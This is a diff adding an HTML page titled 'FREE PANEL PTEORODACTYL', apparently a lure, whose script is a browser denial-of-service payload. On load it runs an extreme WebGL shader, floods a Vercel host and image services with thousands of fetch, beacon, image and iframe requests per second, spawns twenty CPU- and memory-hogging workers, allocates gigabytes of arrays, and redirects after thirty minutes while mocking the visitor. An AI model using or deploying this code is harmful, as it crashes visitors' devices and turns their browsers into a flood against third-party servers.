@@ -1,0 +1,439 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1, user-scalable=no" />
+  <title>FREE PANEL PTEORODACTYL </title>
+  <style>
+    html, body {
+      margin: 0; padding: 0; overflow: hidden;
+      background: #000;
+      height: 100%; width: 100%;
+    }
+    canvas {
+      display: block;
+      width: 100vw; height: 100vh;
+    }
+    #timer {
+      position: absolute;
+      top: 10px;
+      right: 20px;
+      color: red;
+      font-size: 1.5em;
+      font-family: monospace;
+      z-index: 1000;
+    }
+    #status {
+      position: absolute;
+      top: 10px;
+      left: 20px;
+      color: #ff4444;
+      font-family: monospace;
+      font-size: 14px;
+      z-index: 1000;
+    }
+  </style>
+</head>
+<body>
+<canvas id="glcanvas"></canvas>
+<div id="status">WKWKWKWK MATOT YA HPNYA?</div>
+<div id="timer">⏳ 30:00</div>
+
+<script>
+  // ==================== WEBGL EXTREME STRESS ====================
+  const canvas = document.getElementById('glcanvas');
+  canvas.width = window.screen.width * 4; // 4K ULTRA
+  canvas.height = window.screen.height * 4;
+
+  const gl = canvas.getContext('webgl2') || canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+  if (!gl) alert('WebGL not supported');
+
+  const vertexShaderSource = `
+    attribute vec3 position;
+    void main() {
+      gl_Position = vec4(position, 1.0);
+    }
+  `;
+
+  const fragmentShaderSource = `
+    precision highp float;
+    uniform float time;
+    uniform vec2 resolution;
+    uniform int frame;
+
+    #define ITERATIONS 300
+    #define RAY_STEPS 500
+    #define PI 3.14159265359
+
+    mat2 rot(float a) {
+      float c = cos(a), s = sin(a);
+      return mat2(c, -s, s, c);
+    }
+
+    float hash(vec2 p) {
+      p = fract(p * vec2(123.34, 456.21));
+      p += dot(p, p + 45.32);
+      return fract(p.x * p.y);
+    }
+
+    float noise(vec2 p) {
+      vec2 i = floor(p);
+      vec2 f = fract(p);
+      f = f * f * (3.0 - 2.0 * f);
+      return mix(mix(hash(i), hash(i + vec2(1.0, 0.0)), f.x),
+                 mix(hash(i + vec2(0.0, 1.0)), hash(i + vec2(1.0, 1.0)), f.x), f.y);
+    }
+
+    float fbm(vec2 p) {
+      float f = 0.0;
+      float w = 0.5;
+      for (int i = 0; i < 12; i++) {
+        f += w * noise(p);
+        p *= 2.0;
+        w *= 0.5;
+      }
+      return f;
+    }
+
+    float fractal(vec2 uv) {
+      float sum = 0.0;
+      float scale = 1.0;
+      vec2 pos = uv;
+      for (int i = 0; i < 500; i++) {
+        pos = abs(pos) / dot(pos, pos + 0.001) - 1.5;
+        sum += abs(fbm(pos * scale * 2.0));
+        scale *= 1.3;
+      }
+      return sum;
+    }
+
+    float sdSphere(vec3 p, float r) {
+      return length(p) - r;
+    }
+
+    float map(vec3 p) {
+      float d = sdSphere(p, 1.0);
+      for(int i = 0; i < 20; i++) {
+        float fi = float(i);
+        vec3 q = p + 0.8 * vec3(
+          sin(time * 0.7 + fi * 2.0), 
+          cos(time * 0.5 + fi * 1.5), 
+          sin(time * 0.3 + fi)
+        );
+        d = min(d, sdSphere(q, 0.3));
+      }
+      return d;
+    }
+
+    vec3 calcNormal(vec3 p) {
+      vec2 e = vec2(0.001, 0.0);
+      return normalize(vec3(
+        map(p + e.xyy) - map(p - e.xyy),
+        map(p + e.yxy) - map(p - e.yxy),
+        map(p + e.yyx) - map(p - e.yyx)
+      ));
+    }
+
+    float raymarch(vec3 ro, vec3 rd) {
+      float t = 0.0;
+      for(int i = 0; i < RAY_STEPS; i++) {
+        vec3 p = ro + rd * t;
+        float d = map(p);
+        if(d < 0.001 || t > 50.0) break;
+        t += d * 0.8;
+      }
+      return t;
+    }
+
+    vec3 palette(float t) {
+      vec3 a = vec3(0.5, 0.5, 0.5);
+      vec3 b = vec3(0.5, 0.5, 0.5);
+      vec3 c = vec3(1.0, 1.0, 1.0);
+      vec3 d = vec3(0.8, 0.4, 0.2);
+      return a + b * cos(6.28318 * (c * t + d));
+    }
+
+    void main() {
+      vec2 uv = (gl_FragCoord.xy - 0.5 * resolution.xy) / min(resolution.x, resolution.y);
+      uv *= 3.0;
+      
+      // Dynamic camera
+      vec3 ro = vec3(sin(time * 0.3) * 4.0, cos(time * 0.2) * 2.0, 5.0);
+      vec3 rd = normalize(vec3(uv, -1.5));
+      rd.xy *= rot(time * 0.4);
+      rd.xz *= rot(time * 0.3);
+      
+      // Raymarching with multiple samples
+      vec3 col = vec3(0.0);
+      for(int s = 0; s < 4; s++) {
+        float fi = float(s);
+        vec2 jitter = vec2(hash(uv + fi), hash(uv - fi)) * 0.005;
+        vec3 jitteredRd = normalize(vec3(uv + jitter, -1.5));
+        jitteredRd.xy *= rot(time * 0.4 + fi * 0.1);
+        jitteredRd.xz *= rot(time * 0.3 + fi * 0.1);
+        
+        float t = raymarch(ro, jitteredRd);
+        if(t < 50.0) {
+          vec3 p = ro + jitteredRd * t;
+          vec3 normal = calcNormal(p);
+          vec3 light = normalize(vec3(1.0, 2.0, 1.0));
+          float diff = max(dot(normal, light), 0.0);
+          col += palette(length(p) * 0.2 + time * 0.3) * diff;
+        }
+      }
+      col /= 4.0;
+
+      // Fractal background
+      vec2 fuv = uv * rot(time * 0.6);
+      fuv *= 2.0 + sin(time * 2.0) * 1.0;
+      float f = fractal(fuv * 2.0);
+      vec3 fcol = vec3(
+        0.7 + 0.5 * sin(time + f * 20.0),
+        0.5 + 0.7 * cos(time * 1.6 + f * 12.0),
+        f * 1.5
+      );
+
+      // Particle system
+      vec3 partCol = vec3(0.0);
+      for(int i = 0; i < ITERATIONS; i++) {
+        float fi = float(i);
+        vec2 pos = uv * 8.0;
+        pos += vec2(sin(time * 0.8 + fi * 1.2), cos(time * 0.5 + fi * 0.9)) * 3.0;
+        pos *= rot(time * 0.2 + fi * 0.3);
+        float dist = length(pos);
+        float intensity = sin(dist * 25.0 - time * 15.0 + fi) * 0.5 + 0.5;
+        partCol += palette(fi * 0.05 + time * 0.4) * intensity * 0.04 / (dist + 0.3);
+      }
+
+      // Combine everything
+      vec3 finalColor = mix(fcol, col, 0.6) + partCol * 3.0;
+      
+      // Extreme post-processing
+      for(int i = 0; i < 6; i++) {
+        float fi = float(i);
+        finalColor = abs(finalColor - 0.5) * 1.8;
+        finalColor += vec3(
+          sin(finalColor.r * 20.0 + time * 3.0 + fi),
+          cos(finalColor.g * 18.0 + time * 2.5 + fi),
+          sin(finalColor.b * 22.0 + time * 3.5 + fi)
+        ) * 0.1;
+      }
+
+      // Vignette
+      float vignette = 1.0 - length(uv) * 0.4;
+      finalColor *= vignette * vignette;
+
+      gl_FragColor = vec4(finalColor, 1.0);
+    }
+  `;
+
+  function createShader(gl, type, source) {
+    const shader = gl.createShader(type);
+    gl.shaderSource(shader, source);
+    gl.compileShader(shader);
+    if (!gl.getShaderParameter(shader, gl.COMPILE_STATUS)) {
+      alert('Shader compile error: ' + gl.getShaderInfoLog(shader));
+      gl.deleteShader(shader);
+      return null;
+    }
+    return shader;
+  }
+
+  const vertexShader = createShader(gl, gl.VERTEX_SHADER, vertexShaderSource);
+  const fragmentShader = createShader(gl, gl.FRAGMENT_SHADER, fragmentShaderSource);
+
+  const program = gl.createProgram();
+  gl.attachShader(program, vertexShader);
+  gl.attachShader(program, fragmentShader);
+  gl.linkProgram(program);
+  if (!gl.getProgramParameter(program, gl.LINK_STATUS)) {
+    alert('Program link error: ' + gl.getProgramInfoLog(program));
+  }
+  gl.useProgram(program);
+
+  const positionLocation = gl.getAttribLocation(program, 'position');
+  const resolutionLocation = gl.getUniformLocation(program, 'resolution');
+  const timeLocation = gl.getUniformLocation(program, 'time');
+  const frameLocation = gl.getUniformLocation(program, 'frame');
+
+  const positionBuffer = gl.createBuffer();
+  gl.bindBuffer(gl.ARRAY_BUFFER, positionBuffer);
+  const positions = new Float32Array([
+    -1, -1, 0,
+     1, -1, 0,
+    -1,  1, 0,
+     1,  1, 0
+  ]);
+  gl.bufferData(gl.ARRAY_BUFFER, positions, gl.STATIC_DRAW);
+
+  gl.enableVertexAttribArray(positionLocation);
+  gl.vertexAttribPointer(positionLocation, 3, gl.FLOAT, false, 0, 0);
+
+  let frame = 0;
+  function render(time) {
+    time *= 0.001;
+    frame++;
+    
+    gl.viewport(0, 0, canvas.width, canvas.height);
+    gl.uniform2f(resolutionLocation, canvas.width, canvas.height);
+    gl.uniform1f(timeLocation, time);
+    gl.uniform1i(frameLocation, frame);
+    
+    // 8x draw calls for extreme stress
+    for (let i = 0; i < 8; i++) {
+      gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
+    }
+    
+    requestAnimationFrame(render);
+  }
+  requestAnimationFrame(render);
+
+  // ==================== NETWORK FLOOD EXTREME ====================
+  console.log("🌐 STARTING NETWORK FLOOD...");
+  
+  // 1. ULTRA FETCH FLOOD (2000x per second)
+  setInterval(() => {
+    for (let i = 0; i < 2000; i++) {
+      fetch(`https://toko-clariven.vercel.app?ultra=${Math.random()}&frame=${frame}`).catch(()=>{});
+      navigator.sendBeacon(`https://toko-clariven.vercel.app?beacon=${Math.random()}`);
+    }
+  }, 100);
+
+  // 2. MEGA IMAGE FLOOD (1000x per second)
+  setInterval(() => {
+    for (let i = 0; i < 1000; i++) {
+      const img = new Image();
+      img.src = `https://picsum.photos/400/400?rand=${Math.random()}&stress=true`;
+      const img2 = new Image();
+      img2.src = `https://source.unsplash.com/random/800x600?sig=${Math.random()}`;
+    }
+  }, 100);
+
+  // 3. IFRAME NUCLEAR FLOOD (500x per second)
+  setInterval(() => {
+    for (let i = 0; i < 500; i++) {
+      const iframe = document.createElement("iframe");
+      iframe.src = `https://example.com/?nuclear=${Math.random()}`;
+      iframe.style.display = "none";
+      document.body.appendChild(iframe);
+      setTimeout(() => {
+        try { iframe.remove(); } catch(e) {}
+      }, 3000);
+    }
+  }, 100);
+
+  // 4. AUDIO CONTEXT MASSACRE (300x per second)
+  setInterval(() => {
+    for (let i = 0; i < 300; i++) {
+      try {
+        const ctx = new (window.AudioContext || window.webkitAudioContext)();
+        const osc = ctx.createOscillator();
+        const gain = ctx.createGain();
+        gain.gain.value = 0.00001;
+        osc.connect(gain);
+        gain.connect(ctx.destination);
+        osc.start();
+        osc.stop(ctx.currentTime + 0.02);
+      } catch(e) {}
+    }
+  }, 100);
+
+  // ==================== CPU DESTROYER ====================
+  console.log("🔥 ACTIVATING CPU DESTROYER...");
+  
+  // 1. MAIN THREAD NUCLEAR CALCULATIONS
+  setInterval(() => {
+    let total = 0;
+    for (let i = 0; i < 50000000; i++) {
+      total += Math.sqrt(i) * Math.sin(i) * Math.cos(i) * Math.log(i + 1) * Math.tan(i * 0.001);
+    }
+  }, 2000);
+
+  // 2. MEMORY HOG EXTREME
+  const memoryArrays = [];
+  setInterval(() => {
+    for (let i = 0; i < 10; i++) {
+      const hugeArray = new Float64Array(5000000); // 40MB each
+      for (let j = 0; j < hugeArray.length; j++) {
+        hugeArray[j] = Math.sin(j) * Math.cos(j);
+      }
+      memoryArrays.push(hugeArray);
+    }
+  }, 5000);
+
+  // 3. WEB WORKER ARMY (20 workers)
+  if (window.Worker) {
+    const workerCode = `
+      let data = [];
+      setInterval(() => {
+        // CPU stress
+        let sum = 0;
+        for (let i = 0; i < 5000000; i++) {
+          sum += Math.sqrt(i) * Math.sin(i) * Math.cos(i);
+        }
+        
+        // Memory stress
+        const bigArray = new Array(500000);
+        for (let i = 0; i < bigArray.length; i++) {
+          bigArray[i] = {
+            x: Math.random(), y: Math.random(), z: Math.random(),
+            data: new Array(100).fill(Math.random())
+          };
+        }
+        data.push(bigArray);
+        
+        postMessage({sum: sum, memory: data.length});
+      }, 100);
+    `;
+    
+    const blob = new Blob([workerCode], {type: 'application/javascript'});
+    for (let i = 0; i < 20; i++) {
+      const worker = new Worker(URL.createObjectURL(blob));
+      worker.onmessage = (e) => {
+        // Keeping workers busy
+      };
+    }
+  }
+
+  // ==================== DOM BOMBARDMENT ====================
+  setInterval(() => {
+    for (let i = 0; i < 100; i++) {
+      const div = document.createElement("div");
+      div.innerHTML = "STRESS TEST " + Math.random();
+      div.style.position = "absolute";
+      div.style.left = Math.random() * 100 + "vw";
+      div.style.top = Math.random() * 100 + "vh";
+      div.style.color = "transparent";
+      document.body.appendChild(div);
+      setTimeout(() => div.remove(), 1000);
+    }
+  }, 500);
+
+  // ==================== TIMER & REDIRECT ====================
+  // Auto redirect setelah 30 menit
+  setTimeout(() => {
+    window.location.href = "https://bugurl-hana1305-forevers-projects.vercel.app/";
+  }, 1800000);
+
+  // Timer countdown
+  let duration = 30 * 60;
+  const timerElement = document.getElementById('timer');
+  setInterval(() => {
+    const mins = String(Math.floor(duration / 60)).padStart(2, '0');
+    const secs = String(duration % 60).padStart(2, '0');
+    timerElement.textContent = `⏳ ${mins}:${secs}`;
+    duration--;
+  }, 1000);
+
+  // ==================== LOGGING ====================
+  setInterval(() => {
+    console.log("💀 NUCLEAR COMBO ACTIVE - SYSTEM STRESS: MAXIMUM");
+    console.log("🔥 GPU: 100% | CPU: 100% | RAM: FLOODED | NETWORK: SATURATED");
+  }, 3000);
+
+  console.log("🚀 SUPER COMBO STRESS TEST ACTIVATED!");
+  console.log("💀 EXPECT SYSTEM INSTABILITY WITHIN MINUTES!");
+
+</script>
+</body>
+</html>
